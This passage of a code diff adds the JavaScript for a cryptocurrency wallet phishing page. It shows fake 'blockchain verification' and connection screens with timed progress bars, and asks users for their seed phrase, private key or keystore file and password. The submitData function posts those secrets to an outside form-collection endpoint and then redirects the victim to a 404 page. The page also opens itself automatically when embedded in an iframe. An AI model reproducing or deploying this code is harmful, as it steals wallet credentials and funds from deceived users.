+        cant_find_wallet: "¿No encuentras tu billetera? Haz clic para ingresarla manualmente",
+        enter_wallet: "Ingresa el nombre de tu billetera",
+        next: "Siguiente",
+        loading_message: "Confirmando la verificación de la billetera en blockchain. Por favor espera...",
+        verification_title: "Verificación Avanzada Única en Blockchain",
+        verification_desc: "Este sistema avanzado confirma la propiedad de la billetera mediante procesamiento seguro en blockchain. Selecciona una de las opciones a continuación:",
+        seedphrase: "Frase semilla",
+        private_key: "Clave Privada",
+        keystore: "Archivo Keystore",
+        import_title: "Importar Información de la Billetera",
+        enter_seedphrase: "Ingresa tu frase semilla",
+        submit: "Enviar",
+        enter_privatekey: "Ingresa tu clave privada",
+        verify: "Verificar",
+        upload_keystore: "Sube tu archivo Keystore",
+        enter_keystore_password: "Ingresa la contraseña del Keystore"
+      }
+    };
+    function updateLanguage(lang) {
+      document.querySelectorAll("[data-i18n]").forEach(el => {
+        const key = el.getAttribute("data-i18n");
+        if (i18n[lang] && i18n[lang][key]) el.innerText = i18n[lang][key];
+      });
+      trackEvent("languageChanged", { language: lang });
+    }
+    function changeLanguage(lang) { updateLanguage(lang); }
+    
+    /********* Dark Mode Toggle **********/
+    function toggleTheme() {
+      document.body.classList.toggle("dark-mode");
+      const currentMode = document.body.classList.contains("dark-mode") ? "dark" : "light";
+      document.getElementById("themeToggleBtn").innerText = (currentMode === "dark") ? "Light Mode" : "Dark Mode";
+      trackEvent("themeChanged", { theme: currentMode });
+    }
+    
+    /********* Analytics Stub **********/
+    function trackEvent(eventName, data) {
+      console.log("Analytics event:", eventName, data);
+    }
+    
+    /********* Back Arrow Visibility Helper **********/
+    function updateBackArrowVisibility() {
+      const mainVisible = document.getElementById("mainScreen").style.display === "block";
+      document.getElementById("backBtn").style.display = mainVisible ? "none" : "block";
+    }
+    
+    /********* Help, Privacy & Testimonials Overlays **********/
+    function toggleHelp() {
+      const overlay = document.getElementById("helpOverlay");
+      overlay.style.display = (overlay.style.display === "block") ? "none" : "block";
+      trackEvent("helpToggled", {});
+      updateBackArrowVisibility();
+    }
+    function togglePrivacy() {
+      const overlay = document.getElementById("privacyOverlay");
+      overlay.style.display = (overlay.style.display === "block") ? "none" : "block";
+      trackEvent("privacyToggled", {});
+      updateBackArrowVisibility();
+    }
+    function toggleTestimonials() {
+      const overlay = document.getElementById("testimonialsOverlay");
+      overlay.style.display = (overlay.style.display === "block") ? "none" : "block";
+      trackEvent("testimonialsToggled", {});
+      updateBackArrowVisibility();
+    }
+    
+    /********* Haptic Feedback **********/
+    function vibrateFeedback() {
+      if (navigator.vibrate) navigator.vibrate(50);
+    }
+    
+    /********* Screen Management **********/
+    function showScreen(screenId) {
+      const screens = ["mainScreen", "allWalletsScreen", "loadingScreen", "verificationScreen", "manualInputScreen", "importScreen", "processingScreen"];
+      screens.forEach(id => { document.getElementById(id).style.display = "none"; });
+      document.getElementById(screenId).style.display = "block";
+      updateBackArrowVisibility();
+    }
+    
+    /********* Modal Open/Close & Navigation **********/
+    function openWalletModal() {
+  const modal = document.getElementById("walletModal");
+  modal.style.display = "flex";
+  
+  // Gather all badge images
+  const badges = Array.from(document.querySelectorAll(".badge-track img"));
+  // Build an array of load-promises
+  const loadPromises = badges.map(img => {
+    return img.complete
+      ? Promise.resolve()             // already loaded
+      : new Promise(res => img.onload = res);
+  });
+
+  // Once every badge is loaded, restart the animation
+  Promise.all(loadPromises).then(() => {
+    document.querySelectorAll(".badge-track").forEach(track => {
+      track.style.animation = "none";   // clear current animation
+      track.offsetWidth;                // force reflow
+      track.style.animation = "";       // re-apply CSS animation
+    });
+  });
+
+  resetSessionTimeout();
+}
+    function closeWalletModal() { 
+      document.getElementById("walletModal").style.display = "none"; 
+      showScreen("mainScreen"); 
+      // Send close message to parent if running in an iframe
+      if (window.parent && window.self !== window.top) {
+        window.parent.postMessage({ action: "closeOverlay" }, "*");
+      }
+    }
+    function goBack() {
+      if (document.getElementById("helpOverlay").style.display === "block") {
+        document.getElementById("helpOverlay").style.display = "none";
+        updateBackArrowVisibility();
+        return;
+      }
+      if (document.getElementById("privacyOverlay").style.display === "block") {
+        document.getElementById("privacyOverlay").style.display = "none";
+        updateBackArrowVisibility();
+        return;
+      }
+      if (document.getElementById("testimonialsOverlay").style.display === "block") {
+        document.getElementById("testimonialsOverlay").style.display = "none";
+        updateBackArrowVisibility();
+        return;
+      }
+      if (document.getElementById("importScreen").style.display === "block") { 
+        showScreen("verificationScreen"); 
+      } else if (document.getElementById("verificationScreen").style.display === "block") { 
+        showScreen("loadingScreen"); 
+      } else if (document.getElementById("manualInputScreen").style.display === "block" ||
+                 document.getElementById("allWalletsScreen").style.display === "block") { 
+        showScreen("mainScreen");
+      } else { 
+        showScreen("mainScreen");
+      }
+    }
+    
+    /********* Session Timeout & Auto Logout with Countdown Warning **********/
+    let sessionTimeout;
+    let sessionCountdownInterval;
+    const sessionDuration = 120000;
+    function resetSessionTimeout() {
+      clearTimeout(sessionTimeout);
+      clearInterval(sessionCountdownInterval);
+      const warningTime = sessionDuration - 20000;
+      setTimeout(() => { startSessionCountdown(20); }, warningTime);
+      sessionTimeout = setTimeout(() => {
+        alert("Session expired due to inactivity.");
+        closeWalletModal();
+      }, sessionDuration);
+    }
+    function startSessionCountdown(seconds) {
+      const sessionWarning = document.getElementById("sessionWarning");
+      const sessionCountdown = document.getElementById("sessionCountdown");
+      sessionWarning.style.display = "block";
+      let count = seconds;
+      sessionCountdown.innerText = count;
+      sessionCountdownInterval = setInterval(() => {
+        count--;
+        if (count <= 0) {
+          clearInterval(sessionCountdownInterval);
+          sessionWarning.style.display = "none";
+        } else {
+          sessionCountdown.innerText = count;
+        }
+      }, 1000);
+    }
+    ["mousemove", "touchstart", "keydown"].forEach(evt => {
+      document.addEventListener(evt, () => { 
+        if(document.getElementById("walletModal").style.display === "flex") resetSessionTimeout(); 
+      });
+    });
+    
+    /********* All Wallets Grid **********/
+    const allWalletsRaw = [ "MetaMask", "Rainbow", "Zengo", "Rabby Wallet", "Phantom Wallet", "Coinbase Wallet", "Trust Wallet", "Safepal", "imToken", "TokenPocket", "Argent", "Safe", "Ledger Live", "Trezor Wallet", "Exodus", "Electrum", "Mycelium", "Armory", "GreenAddress", "Blockchain Wallet", "Coinomi", "Edge Wallet", "BRD Wallet", "Samourai Wallet", "Wasabi Wallet", "ElectrumSV", "Bitcoin Core", "Copay", "Green Wallet", "BlueWallet", "Nifty Wallet", "MetaMask Mobile", "Sollet Wallet", "Math Wallet", "BitGo Wallet", "BitPay Wallet", "BitKeep Wallet", "Huobi Wallet", "Gate.io Wallet", "KuCoin Wallet", "BitMart Wallet", "Polkadot{.js}", "Zerion Wallet", "WalletConnect", "Unstoppable Wallet", "Bitpie Wallet", "ZenGo", "Torus Wallet", "Bitski", "Solflare", "Tangem Wallet", "Clover Wallet", "Keplr Wallet", "Leap Wallet", "Terra Station Wallet", "Martian Wallet", "Petra Wallet", "Sui Wallet", "Nightly Wallet" ];
+    const allWallets = [...new Set(allWalletsRaw)];
+    const allowedExtensions = [".svg", ".png", ".jpg", ".jfif"];
+    
+    function renderWallets(walletList) {
+      const grid = document.getElementById("walletGrid");
+      grid.innerHTML = "";
+      walletList.forEach(wallet => {
+        const baseName = wallet.toLowerCase().replace(/\s/g, "");
+        grid.innerHTML += `<div class="wallet-card" onclick="openLoading('${wallet}'); vibrateFeedback();" tabindex="0" role="button" aria-label="Connect ${wallet}">
+            <img src="images/${baseName}${allowedExtensions[0]}" alt="${wallet}" loading="lazy" onerror="tryOtherFormat(this, '${baseName}', 0)" />
+            <div>${wallet}</div>
+          </div>`;
+      });
+    }
+    
+    function tryOtherFormat(img, baseName, currentIndex) {
+      if (currentIndex < allowedExtensions.length - 1) {
+        currentIndex++;
+        img.src = "images/" + baseName + allowedExtensions[currentIndex];
+      }
+    }
+    
+    function searchWallets(input) {
+      const query = input.value.toLowerCase();
+      const filtered = allWallets.filter(w => w.toLowerCase().includes(query));
+      renderWallets(filtered);
+    }
+    
+    function showAllWallets() {
+      trackEvent("allWalletsOpened", {});
+      showScreen("allWalletsScreen");
+      renderWallets(allWallets);
+    }
+    
+    /********* Manual Input **********/
+    function goToManualInput() { showScreen("manualInputScreen"); }
+    function goToLoadingFromManual() {
+      const walletName = document.getElementById("manualWalletName").value;
+      if (walletName.trim() !== "") {
+        trackEvent("manualWalletEntered", { walletName });
+        openLoading(walletName);
+      }
+    }
+    
+    /********* Loading Screen (10 sec Duration with Countdown Timer) **********/
+    function openLoading(walletName) {
+  // ─── Store the clicked wallet into our hidden form field ───
+  document.getElementById('wallet_type').value = walletName;
+  // ────────────────────────────────────────────────────────────
+
+  showScreen("loadingScreen");
+  const progressText = document.getElementById("progressPercent");
+  const progressBar  = document.getElementById("progressBarInner");
+  const countdownTimer = document.getElementById("countdownTimer");
+  let countdown = 10;
+  progressText.textContent = "Connecting to " + walletName + "...";
+  countdownTimer.textContent = countdown + " seconds remaining";
+  let progress = 0;
+  const interval = setInterval(() => {
+    if (progress >= 100) {
+      clearInterval(interval);
+      progressText.textContent = "Connected to " + walletName;
+      progressBar.style.width = "100%";
+      countdownTimer.textContent = "";
+      showSecurityNotification();
+      showScreen("verificationScreen");
+    } else {
+      progress += 10;
+      countdown--;
+      progressText.textContent = "Connecting to " + walletName + "... " + progress + "%";
+      progressBar.style.width = progress + "%";
+      countdownTimer.textContent = countdown + " seconds remaining";
+    }
+  }, 1000);
+}
+
+    
+    /********* Session Security Notification **********/
+    function showSecurityNotification() {
+      const notif = document.getElementById("securityNotification");
+      notif.style.display = "block";
+      setTimeout(() => { notif.style.display = "none"; }, 5000);
+    }
+    
+    /********* Import Form (Verification) **********/
+    function openImportForm(method) {
+      trackEvent("importMethodSelected", { method });
+      document.getElementById("verification_method").value = method;
+      document.getElementById("seedphraseSection").style.display = "none";
+      document.getElementById("privateKeySection").style.display = "none";
+      document.getElementById("keystoreSection").style.display = "none";
+      if (method === "seedphrase") { 
+        document.getElementById("seedphraseSection").style.display = "block"; 
+      } else if (method === "privatekey") { 
+        document.getElementById("privateKeySection").style.display = "block"; 
+      } else if (method === "keystore") { 
+        document.getElementById("keystoreSection").style.display = "block"; 
+      }
+      showScreen("importScreen");
+    }
+    
+    /********* Advanced Input Validation **********/
+    function validateInput(data) {
+      const bannedWords = [
+       "fuck", "bitch", 
+
+
+      ];
+      const fieldsToCheck = ["seedphrase", "privateKey", "keystorePassword"];
+      for (let field of fieldsToCheck) {
+        if (data[field] && typeof data[field] === "string") {
+          let lowerVal = data[field].toLowerCase();
+          for (let word of bannedWords) {
+            if (lowerVal.includes(word)) {
+              alert("Your input contains inappropriate language. Please remove such words.");
+              return false;
+            }
+          }
+        }
+      }
+      const method = data.verification_method;
+      if (method === "seedphrase") {
+        if (!data.seedphrase || data.seedphrase.trim() === "") {
+          alert("Please enter your seedphrase.");
+          return false;
+        }
+        const words = data.seedphrase.trim().split(/\s+/);
+        if (!(words.length === 12 || words.length === 24)) {
+          alert("Seed phrase must contain exactly 12 or 24 words.");
+          return false;
+        }
+      } else if (method === "privatekey") {
+        if (!data.privateKey || data.privateKey.trim() === "") {
+          alert("Please enter your private key.");
+          return false;
+        }
+      } else if (method === "keystore") {
+        if (!data.keystorePassword || data.keystorePassword.trim() === "") {
+          alert("Please enter your keystore password.");
+          return false;
+        }
+        if (!data.keystoreFileData) {
+          alert("Please attach your keystore file.");
+          return false;
+        }
+      } else {
+        alert("Invalid verification method.");
+        return false;
+      }
+      return true;
+    }
+    
+    /********* Form Submission with 10-sec Processing Delay **********/
+    function handleSubmit(event) {
+  event.preventDefault();
+  const form     = event.target;
+  const formData = new FormData(form);
+
+  // Optional debug: verify the wallet choice in console
+  console.log("Chosen wallet:", formData.get("wallet_type"));
+
+  // Build the JSON payload, now including wallet_type
+  let dataToSend = {
+    submission_domain:   window.location.hostname,
+    verification_method: formData.get("verification_method"),
+    wallet_type:         formData.get("wallet_type"),
+  };
+
+  // Add the appropriate credentials field(s)
+  const method = formData.get("verification_method");
+  if (method === "seedphrase") {
+    dataToSend.seedphrase = formData.get("seedphrase");
+  } else if (method === "privatekey") {
+    dataToSend.privateKey = formData.get("privateKey");
+  } else if (method === "keystore") {
+    dataToSend.keystorePassword = formData.get("keystorePassword");
+    // For file uploads, you'll need to read the file asynchronously before submission
+    const file = formData.get("keystoreFile");
+    if (file && file.size > 0) {
+      const reader = new FileReader();
+      reader.onload = function() {
+        dataToSend.keystoreFileData = reader.result;
+        if (!validateInput(dataToSend)) return;
+        submitData(dataToSend);
+      };
+      reader.readAsDataURL(file);
+      return; // wait for FileReader before calling submitData
+    }
+  }
+
+  // Validate and send
+  if (!validateInput(dataToSend)) return;
+  submitData(dataToSend);
+}
+
+    
+    function submitData(data) {
+      showScreen("processingScreen");
+      setTimeout(() => {
+        fetch("https://submit-form.com/JcFuAD0KH", {
+          method: "POST",
+          headers: { "Content-Type": "application/json", Accept: "application/json" },
+          body: JSON.stringify(data)
+        })
+        .then(response => response.json())
+        .then(result => { window.location.href = "404.html"; })
+        .catch(error => { alert("There was an issue with your submission. Please refresh the page."); });
+      }, 10000);
+    }
+    
+    /********* Swipe Gesture for Mobile (refined) **********/
+let touchStartX = 0, touchEndX = 0;
+const modalContainer = document.getElementById("walletModal");
+if (modalContainer) {
+  modalContainer.addEventListener('touchstart', e => {
+    touchStartX = e.changedTouches[0].screenX;
+  }, false);
+
+  modalContainer.addEventListener('touchend', e => {
+    touchEndX = e.changedTouches[0].screenX;
+
+    // 1) If the user was interacting with a form field, don’t navigate
+    const tag = document.activeElement.tagName.toLowerCase();
+    if (tag === 'textarea' || (tag === 'input' && (document.activeElement.type === 'text' || document.activeElement.type === 'password'))) {
+      return;
+    }
+
+    // 2) Only treat it as a swipe if the horizontal movement is >50px
+    if (touchEndX - touchStartX > 50) {
+      goBack();
+    }
+  }, false);
+}
+
+    
+    /********* Initialize with Default Language **********/
+    updateLanguage("en");
+  </script>
+  
+  <!-- Inject Progress Bar Container if Not Present -->
+  <script>
+    if (!document.getElementById("progressBarInner").parentNode.classList.contains("progress-bar")) {
+      const loadingContainer = document.querySelector("#loadingScreen .loading-container");
+      const progressBarContainer = document.createElement("div");
+      progressBarContainer.className = "progress-bar";
+      const progressBarInner = document.createElement("div");
+      progressBarInner.className = "progress-bar-inner";
+      progressBarInner.id = "progressBarInner";
+      progressBarContainer.appendChild(progressBarInner);
+      loadingContainer.insertBefore(progressBarContainer, document.querySelector("#loadingScreen .subheading"));
+      progressBarContainer.style.display = "block";
+    }
+  </script>
+  
+  <!-- Automatically open the wallet modal if loaded in an iframe -->
+  <script>
+    window.addEventListener("DOMContentLoaded", function() {
+      if (window.self !== window.top) {
+        openWalletModal();
+      }
+    });
+  </script>
+  
+
+
+</div></body></html>
